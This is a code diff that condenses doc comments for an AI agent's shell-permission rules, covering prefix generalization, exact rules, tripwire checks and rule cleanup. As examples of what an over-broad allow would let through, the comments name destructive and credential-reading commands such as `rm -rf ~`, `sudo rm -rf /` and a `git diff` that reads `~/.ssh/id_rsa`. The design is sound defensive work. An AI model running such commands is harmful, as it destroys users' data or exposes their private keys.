- * one command), or whose pattern, with its `*` taken out, trips the same check itself:
- * the user named the dangerous part (`git push --force*`, `cat ~/.ssh/*`). A pattern
- * of just `*` names nothing. When no sub-command trips anything on its own, the
- * command's tripwire came from context no rule names (a reading of the whole line, or
- * a working directory outside the workspace), and this returns false.
+ * Each tripping sub-command (a workspace `cd` aside) needs an `exact` allow, or one whose
+ * pattern without its `*` trips the same check (`git push --force*`, `cat ~/.ssh/*`); a
+ * bare `*` names nothing. If no sub-command trips on its own (the whole line or an
+ * outside cwd tripped), returns false.
  */
 export function shellAllowCoversTripwires(
   rules: PermissionRule[],
@@ -2815,65 +2671,28 @@ function isCountOnlyPager(tokens: string[]): boolean {
 }
 
 /**
- * The permission-rule pattern(s) to persist when the user picks "Always allow" on a
- * `run_shell` call. Storing the exact command bakes in one-off arguments (and the
- * `cd <dir> &&` prelude agents habitually prepend), so every near-identical command
- * spawns its own rule and the Permissions panel fills with noise. Instead this returns
- * a small set of generalized, per-sub-command prefixes:
+ * The pattern(s) "Always allow" persists for a `run_shell` call: generalized
+ * per-sub-command prefixes, so near-identical commands share a rule. Never empty; allow
+ * only (a deny is stored as typed).
  *
- * - The command is split into its chained sub-commands (the same split the matcher
- *   uses), so `cd /repo && npm install foo` yields a rule for `npm install`, not the
- *   whole line.
- * - A directory change the matcher skips (a `cd <dir>` into the workspace, see
- *   {@link isWorkspaceCwdChange}) is dropped: it needs no rule and only adds noise. Any
- *   other (a bare `cd`, `cd -`, `popd`, `cd $DIR`, and, given the run's `roots`, a `cd`
- *   out of them) is kept whole, since the matcher gates it, and saved exact (see
- *   {@link shellAllowRule}). Without `roots` (cleaning up saved rules), a `cd` that
- *   names its directory is dropped wherever it points.
- * - A sub-command shaped `<program> <verb> …` where `<verb>` is a bare word (e.g.
- *   `git status`, `npm install`) generalizes to that two-token prefix, so repeated
- *   invocations with different trailing arguments collapse onto one rule.
- * - Anything else — a lone program, a program whose next token is a flag/path, an
- *   env-prefixed command, or a command wrapper (`sudo`/`env`/`xargs`/… — see
- *   {@link COMMAND_WRAPPERS}) whose second token is another program — is kept verbatim,
- *   so raw operations like `cat x`, `rm -rf y`, or `sudo rm -rf z` are NOT silently
- *   broadened to `cat`/`rm`/`sudo rm`. A program spelled with `*` (`./*.sh run`, or
- *   `$'\x2a'` decoded) is kept verbatim too, since its two-token prefix would be a glob
- *   over other programs.
- *   Only a verbatim pattern can therefore hold `*`, and that one is saved exact (see
- *   {@link shellAllowRule}). So is a program whose quoting or escaping the prefix would
- *   drop (`'~/bin/x' status`, `\~/bin/x status`, `"my tool" status`): written bare, the
- *   prefix would name a different program, and would not cover the command it was
- *   saved for.
- * - The program and verb are the words bash runs (see {@link tokenizeShellCommand}), so
- *   a quoted or escaped `cd` or wrapper is the one it runs: `\sudo rm -rf x` stays
- *   verbatim rather than saving a `\sudo rm` prefix that covers `sudo rm -rf /`, and
- *   `"cd"k deploy` is the command `cdk deploy`, not a dropped `cd`. A word shaped like
- *   `VAR=value` once its quotes come off (`F"OO"=1`) stays verbatim too.
- * - A verbatim sub-command is saved with only its unquoted blanks collapsed (see
- *   {@link shellRuleText}): `rm   'my  file'` is saved as `rm 'my  file'`, and
- *   `find . -delete \ ` keeps the escaped space that makes it a different command
- *   from `find . -delete`.
- *
- * - A `head`/`tail` whose arguments are only line/byte counts (`tail -60`, `head -c 4000`,
- *   `head -n 30`) collapses to the bare program: it's slicing piped output, and keeping
- *   the count mints a new rule per number. One with a file operand stays exact, so a
- *   rule for paging stdin is never broadened into one naming a file.
- *
- * - A sub-command that sets off a tripwire on its own (it leaves the workspace, given
- *   `roots`, see {@link shellReferencesExternalPath}, or throws away work, see
- *   {@link shellDiscardsWork}) is kept verbatim and saved exact. A prefix never covers
- *   a tripwire (see {@link shellAllowCoversTripwires}), so `git push` saved from
- *   `git push --force origin x` would ask again every time; the exact command is what
- *   the user approved, and nothing wider.
- * - So is a program that runs a command string or an arbitrary workload: a shell
- *   (`bash script.sh`, `sh -c '...'`), `eval`, `ssh` and `watch` (which join their
- *   words into a command), and `docker`/`podman` `run`/`exec`, `kubectl`
- *   `exec`/`run`/`debug` (see {@link runsArbitraryCommand}). As a prefix, `ssh myhost`
- *   would allow `ssh myhost 'anything'`, and `docker run` any image doing anything.
- *
- * Used only for the ALLOW case; a deny is always stored exactly (a broadened deny is
- * dangerous). Never returns an empty list.
+ * - Split like the matcher; a `cd` it skips ({@link isWorkspaceCwdChange}) is dropped.
+ *   Any other directory change (bare `cd`, `cd -`, `popd`, `cd $DIR`, a `cd` out of
+ *   `roots`) is kept and saved exact. Without `roots` (rule cleanup), a `cd` naming its
+ *   directory is dropped.
+ * - `<program> <verb> …` with a bare-word verb becomes `<program> <verb>`.
+ * - Kept verbatim (never broadened to `cat`/`rm`/`sudo rm`): a lone program, a flag or
+ *   path second token, an env prefix (also `F"OO"=1`), a {@link COMMAND_WRAPPERS}
+ *   wrapper, a program holding `*` (its prefix would glob other programs), and a
+ *   program whose quoting the prefix would drop (`"my tool" status`). Program and verb
+ *   are bash's words, so `\sudo rm -rf x` stays verbatim and `"cd"k` is `cdk`.
+ * - A verbatim pattern has only unquoted blanks collapsed ({@link shellRuleText}); one
+ *   holding `*` is saved exact ({@link shellAllowRule}).
+ * - `head`/`tail` with only count flags becomes the bare program; one with a file stays.
+ * - Saved verbatim and exact, since a prefix never covers them: a sub-command that trips
+ *   a tripwire on its own ({@link shellReferencesExternalPath} given `roots`,
+ *   {@link shellDiscardsWork}), and one that runs an arbitrary command
+ *   ({@link runsArbitraryCommand}: shells, `eval`, `ssh`, `watch`, container `run`/`exec`;
+ *   `ssh myhost` would allow `ssh myhost 'anything'`).
  */
 export function shellRulePatterns(command: string, roots?: string[], pathExists?: (p: string) => boolean): string[] {
   return shellRuleEntries(command, roots, pathExists).map((e) => e.match)
@@ -2937,17 +2756,13 @@ const CONTAINER_RUN_VERBS: Record<string, ReadonlySet<string>> = {
 }
 
 /**
- * Whether a sub-command (its words as bash builds them) hands what follows to something
- * that runs it: a shell or `su` (see {@link SHELL_PROGRAMS}), a program that joins its
- * words into a command (see {@link JOINED_COMMAND_PROGRAMS}), or a container or pod
- * runner's `run`/`exec` (`docker container run` and `docker compose exec` too). Its
- * two-token prefix would allow any command at all.
- *
- * Leading `VAR=value` words are looked past, and behind a command wrapper (`env`,
- * `sudo`, `timeout 60`, `xargs`, ...; see {@link COMMAND_WRAPPERS}) every later word is
- * read as the possible program, since the wrapper's own options and arguments
- * (`timeout 60`, `sudo -u x`, `nice -n 5`) can't be told apart from it without
- * modelling each one. Reading too many words only saves a rule exact.
+ * Whether a sub-command (bash words) hands what follows to something that runs it, so
+ * its two-token prefix would allow any command: a shell or `su` ({@link SHELL_PROGRAMS}),
+ * a word-joining runner ({@link JOINED_COMMAND_PROGRAMS}), or a container/pod
+ * `run`/`exec` (also `docker container run`, `docker compose exec`). `VAR=value` words
+ * are skipped, and behind a {@link COMMAND_WRAPPERS} wrapper every later word is tried
+ * as the program, since wrapper options (`sudo -u x`) aren't modelled; over-reading only
+ * saves a rule exact.
  */
 function runsArbitraryCommand(tokens: string[]): boolean {
   let i = 0
@@ -2986,15 +2801,10 @@ function holdsShellStar(s: string): boolean {
 }
 
 /**
- * The `run_shell` allow rule saved for one pattern from {@link shellRulePatterns}. A
- * pattern holding `*` (see {@link holdsShellStar}) is a sub-command kept verbatim, and
- * the matcher would read that `*` as a wildcard: approving `rm *` would allow
- * `rm -rf ~`, and approving `find . -name "*.ts"` would allow
- * `find . -name x -delete -name y.ts`. So it is `exact`, covering the approved
- * sub-command only. So is a directory change: as a prefix, `cd` would cover every
- * `cd` and `cd -` would cover `cd - x`. So is one {@link shellRuleEntries} marks
- * (`forceExact`). Every other pattern keeps its prefix meaning (`git status` also
- * covers `git status -s`).
+ * The `run_shell` allow rule saved for one pattern from {@link shellRulePatterns}. It is
+ * `exact` when the pattern holds `*` ({@link holdsShellStar}; as a wildcard, approving
+ * `rm *` would allow `rm -rf ~`), is a directory change (`cd` would cover every `cd`), or
+ * `forceExact` is set ({@link shellRuleEntries}). Otherwise a prefix rule.
  */
 function shellAllowRule(match: string, forceExact = false): PermissionRule {
   return forceExact || holdsShellStar(match) || isCwdOnly(match)
@@ -3028,34 +2838,16 @@ function subjectArgKeys(toolName: string): string[] {
 }
 
 /**
- * The rule(s) an "Always allow" / "Always deny" on a call persists, each for the
- * call's own tool.
+ * The rule(s) an "Always allow" / "Always deny" persists, each for the call's own tool.
  *
- * - An ALLOW on `run_shell` stores generalized per-sub-command prefixes (see
- *   {@link shellRulePatterns}, given the run's `roots` so a `cd` out of them is kept),
- *   except that a sub-command kept verbatim and holding `*`, changing directory,
- *   setting off a tripwire, or running an arbitrary command is exact (see
- *   {@link shellAllowRule}); a shell deny stays as typed (a broadened deny is risky).
- * - Any other ALLOW (but the web tools below) is `exact` (see
- *   {@link PermissionRule.exact}): it covers the one path the user approved. Saved as a glob instead, a model-chosen
- *   path would widen it: a file named `*` would allow every write, and a directory
- *   path would allow everything inside it.
- * - `apply_patch` stores one rule per file the patch touches, so a later patch is
- *   auto-approved only when every file it touches is covered (see {@link matchRule}).
- *   A patch that names no file stores nothing: the only pattern left would be `*`,
- *   which would allow (or deny) every patch to every file.
- * - An allow on a call that passes its subject argument blank (`path: ''`) stores
- *   nothing, for the same reason.
- * - An ALLOW on `web_fetch` stores the URL's origin (`https://host`, port kept) as a
- *   prefix rule, which the matcher reads as that origin and every path under it (see
- *   {@link patternMatches}): the user approved the site, and an exact URL would never
- *   match again. A URL without an http(s) origin, or whose origin holds `*`, stores
- *   nothing.
- * - An ALLOW on `web_search` stores `*`: every query goes to the one search provider
- *   the user configured, so an exact query would never match again either.
- * - A DENY stores the subject as a glob, so it can only be broader than the call
- *   (tightening). A tool whose calls carry no subject argument at all stores `*` (the
- *   rule then names the tool itself).
+ * - `run_shell` allow: {@link shellRulePatterns} (with `roots`), exact where
+ *   {@link shellAllowRule} says; a shell deny stays as typed.
+ * - Other allows are `exact`: as a glob, a model-chosen path (`*`, a directory) would widen.
+ * - `apply_patch`: one rule per touched file. A patch naming no file, or any allow whose
+ *   subject arg is blank, stores nothing (the only pattern left, `*`, covers everything).
+ * - `web_fetch` allow: the URL's origin as a prefix rule ({@link patternMatches}); none
+ *   for a non-http(s) origin or one holding `*`. `web_search` allow: `*` (one provider).
+ * - A deny stores the subject as a glob (only tightens); a tool with no subject arg, `*`.
  */
 export function persistedRules(
   action: 'allow' | 'deny',
@@ -3085,22 +2877,13 @@ export function persistedRules(
 }
 
 /**
- * Whether the current `rules` already resolve `sample` (a command, path, URL, or query
- * that a new rule would target) to ALLOW. Used to skip persisting a rule an existing,
- * broader rule already covers, so "Always allow" never piles up redundant entries.
- * Pass the run's `roots`, the same ones the gate matches with, so a relative path
- * resolves to the file the gate would check (without them it anchors at the cwd).
+ * Whether `rules` already resolve `sample` to ALLOW, so "Always allow" can skip saving a
+ * redundant rule. Pass the gate's `roots` so relative paths resolve the same way.
  *
- * For `run_shell`, a sample that sets off a tripwire counts as allowed only when the
- * rules also cover that tripwire (see {@link shellAllowCoversTripwires}): a `git diff`
- * prefix matches `git diff --no-index /dev/null ~/.ssh/id_rsa` but no longer lets it
- * run unasked, so the exact rule "Always allow" saves for it is not redundant. Without
- * `roots` every absolute path reads as outside, which only keeps a rule.
- *
- * `line` is the whole `run_shell` command `sample` was taken from. When that line trips
- * only as a whole (see {@link shellRuleEntries}), only an identical exact allow makes the
- * sample's exact rule redundant: a `psql db` prefix matches the piece but doesn't cover
- * the line.
+ * For `run_shell`, a tripping sample counts only if the rules cover the tripwire too
+ * ({@link shellAllowCoversTripwires}); without `roots` every absolute path reads as
+ * outside, which only keeps a rule. If `line` (the whole command) trips only as a whole,
+ * only an identical exact allow counts: a `psql db` prefix doesn't cover the line.
  */
 export function alreadyAllowedAsRule(
   rules: PermissionRule[],
@@ -3139,50 +2922,23 @@ function isDeadShellPattern(match: string): boolean {
 }
 
 /**
- * Rewrite a permission-rule list into an equivalent-but-tidier one, backing the
- * Settings panel's "Clean up rules" action. It:
+ * Tidy a rule list for Settings' "Clean up rules". Pure and order-stable; deny, ask, and
+ * non-shell rules are kept verbatim (exact duplicates dropped). For `run_shell` allows:
  *
- * - Re-runs each `run_shell` ALLOW rule through {@link shellRulePatterns}, collapsing a
- *   pile of exact, `cd`-prefixed commands onto a handful of generalized prefixes —
- *   EXCEPT a rule is left exactly as-is when any generalization of it would newly cover
- *   an existing deny rule, so a narrower deny is never silently shadowed.
- * - Leaves a `run_shell` allow as it is when it splits into more than one sub-command:
- *   one that chains commands (`git status && rm -rf x`), or one a command or process
- *   substitution comes out of (`rm -rf $(cat list)`, even `$(git status)`). Split up, it
- *   would allow each piece on its own, which no one approved: `rm -rf x` alone, or
- *   `cat list` and the prefix `rm -rf`, which covers `rm -rf ~`. A `cd` into the
- *   workspace is no piece (the matcher skips it), so `cd /r && npm install foo` still
- *   becomes `npm install`, while `cd - && npm install foo` stays whole. Such a rule is
- *   split only when, for each piece, another shell allow already allows all of it and
- *   either comes first or no deny/ask overlaps the piece, so splitting allows nothing
- *   new (and the pieces mostly go as redundant). For a prefix piece that takes a plain
- *   prefix allow it extends: an exact rule or a glob can match the piece's text and
- *   still miss its extensions.
- * - Drops any allow rule already covered by an earlier kept allow rule, and any exact
- *   duplicate — preserving order, so the order of allow and ask rules keeps its meaning.
- * - Drops a `run_shell` allow covered by a LATER, broader allow (`ls -la "dir"` before
- *   `ls -la`) when no deny/ask rule overlaps it, since nothing between the two can then
- *   change its verdict.
- * - Drops dead `run_shell` fragments an older splitter minted by cutting `2>&1` at the
- *   `&`: a pattern ending in a dangling redirect (`… 2>`, which no real command matches)
- *   and a bare fd number (`1`, not a command). Also drops rules that are pure shell
- *   scaffolding (`done`, `fi`, `for f`), and re-generalizes keyword-prefixed ones
- *   (`do wc` becomes `wc`), since segments are matched with that scaffolding stripped.
- * - Keeps every `exact` rule exact (it is never re-generalized), and never treats one
- *   as covering a broader rule: an exact `src` allows only `src`, so a later glob or
- *   prefix `src` allow is not redundant after it.
- * - Saves a sub-command it pulls out of a `run_shell` allow exact when it holds `*`,
- *   as "Always allow" does (see {@link shellAllowRule}): `cd /r && rm *` becomes an
- *   exact `rm *`, not a glob that allows `rm -rf ~`. A rule that is already its own
- *   pattern (`rm *`, `git *`) is left as it is: nothing records whether "Always allow"
- *   saved it or the user typed it as a glob on purpose, and the two read the same.
+ * - Each is re-generalized via {@link shellRulePatterns} (`git status -s` becomes
+ *   `git status`, the one broadening), unless that would newly cover a deny.
+ * - One that splits into several sub-commands (a chain, or a substitution lifted out:
+ *   `rm -rf $(cat list)` would leave the prefix `rm -rf`) stays whole unless every piece
+ *   is already allowed by another allow that comes first or that no deny/ask overlaps (a
+ *   prefix piece needs a plain prefix allow). A workspace `cd` is no piece.
+ * - Allows covered by an earlier kept allow, or by a later broader prefix allow with no
+ *   overlapping deny/ask, are dropped, as are dead fragments ({@link isDeadShellPattern}:
+ *   `… 2>`, a bare fd number, pure scaffolding); `do wc` becomes `wc`.
+ * - `exact` rules stay exact and never count as covering a broader rule. A piece holding
+ *   `*` is saved exact ({@link shellAllowRule}); a rule that is already its own glob
+ *   (`rm *`) is left alone, since a typed glob and a saved one read the same.
  *
- * The one broadening is the generalization itself: a lone sub-command becomes the
- * prefix "Always allow" would save for it (`git status -s` becomes `git status`).
- * Beyond that, every change drops an allow or splits one into pieces the rules already
- * allow, so the result never allows a command the input didn't. Deny/ask rules and
- * non-shell rules are preserved verbatim (only exact dedupe applies). Pure and
- * order-stable, so the caller can diff old vs new before saving.
+ * So the result never allows a command the input didn't, beyond that generalization.
  */
 export function cleanupPermissionRules(rules: PermissionRule[]): PermissionRule[] {
   const overlapsAny = (gates: PermissionRule[], pattern: string): boolean =>
